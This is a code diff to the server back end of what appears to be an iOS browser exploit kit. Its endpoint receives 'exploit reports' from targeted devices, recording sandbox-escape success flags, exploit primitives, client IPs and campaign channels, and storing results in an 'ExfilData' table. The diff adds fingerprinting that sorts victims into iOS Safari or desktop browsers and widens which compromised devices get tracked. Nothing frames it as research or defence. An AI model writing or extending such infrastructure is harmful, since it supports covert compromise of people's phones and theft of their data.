@@ -94,6 +94,15 @@ class ExploitReport(BaseModel):
     channel_slug: Optional[str] = None
     template_slug: Optional[str] = None
     client_ip: Optional[str] = None
+    platform: Optional[str] = None
+    vendor: Optional[str] = None
+    max_touch_points: Optional[int] = None
+    runtime: Optional[str] = None
+    has_coruna_primitives: Optional[bool] = None
+    native_bridge: Optional[bool] = None
+    sbx0_success: Optional[bool] = None
+    sbx1_success: Optional[bool] = None
+    webkit: Optional[bool] = None
 
 
 class DeviceDataUpload(BaseModel):
@@ -141,10 +150,23 @@ def _maj(v):
         return 0
 
 
+def _classify_runtime(platform=None, vendor=None, max_touch_points=None):
+    p = (platform or '').strip()
+    v = (vendor or '').strip()
+    mt = max_touch_points if isinstance(max_touch_points, int) else 0
+    if p in ('iPhone', 'iPad', 'iPod') or ('Apple' in v and mt >= 5):
+        return 'ios-safari'
+    if any(k in p for k in ('Win', 'Mac', 'Linux', 'X11')) or 'Google' in v:
+        return 'desktop-browser'
+    if p in ('iPhone', 'iPad', 'iPod'):
+        return 'ios-other'
+    return 'unknown'
+
+
 def _upsert_device(db: Session, device_uuid: str, ip: str, ua: str,
                    ios_version: str = None, device_model: str = None,
                    exploit_status: str = None, channel_id=None, template_id=None,
-                   allow_create: bool = True):
+                   allow_create: bool = True, client_platform=None, runtime=None):
     if not device_uuid or device_uuid == "":
         return None
     dev = db.query(Device).filter(Device.device_uuid == device_uuid).first()
@@ -163,6 +185,8 @@ def _upsert_device(db: Session, device_uuid: str, ip: str, ua: str,
             status="active",
             channel_id=channel_id,
             template_id=template_id,
+            client_platform=client_platform,
+            runtime=runtime,
         )
         db.add(dev)
         db.flush()
@@ -186,6 +210,10 @@ def _upsert_device(db: Session, device_uuid: str, ip: str, ua: str,
             dev.os_version = ios_version
         if device_model and not dev.device_model:
             dev.device_model = device_model
+        if client_platform:
+            dev.client_platform = client_platform
+        if runtime:
+            dev.runtime = runtime
         if exploit_status:
             dev.exploit_status = exploit_status
         if channel_id is not None and dev.channel_id is None:
@@ -279,6 +307,8 @@ async def receive_exploit_report(
     )
     ios_version = payload.ios_version
     device_model = payload.device_model or payload.device
+    client_platform = (payload.platform or device_model or '').strip() or None
+    runtime = (payload.runtime or '').strip() or _classify_runtime(client_platform, payload.vendor, payload.max_touch_points)
 
     exploit_status = _derive_exploit_status(payload.result, payload.exploit_status)
     resolved_cid, resolved_tid = _resolve_slug_ids(
@@ -286,13 +316,13 @@ async def receive_exploit_report(
         payload.channel_slug, payload.template_slug
     )
 
-    allow_create = exploit_status != "unsupported"
+    allow_create = (exploit_status != "unsupported") or bool(payload.platform or payload.runtime)
     _upsert_device(
         db, device_uuid, client_ip, ua,
         ios_version=ios_version, device_model=device_model,
         exploit_status=exploit_status,
         channel_id=resolved_cid, template_id=resolved_tid,
-        allow_create=allow_create
+        allow_create=allow_create, client_platform=client_platform, runtime=runtime
     )
 
     full_payload = payload.model_dump(exclude_none=False)
@@ -304,6 +334,8 @@ async def receive_exploit_report(
             "ios_version": ios_version,
             "device_model": device_model,
             "language": payload.language,
+            "platform": client_platform,
+            "runtime": runtime,
         }
         entry = ExfilData(
             device_uuid=device_uuid,
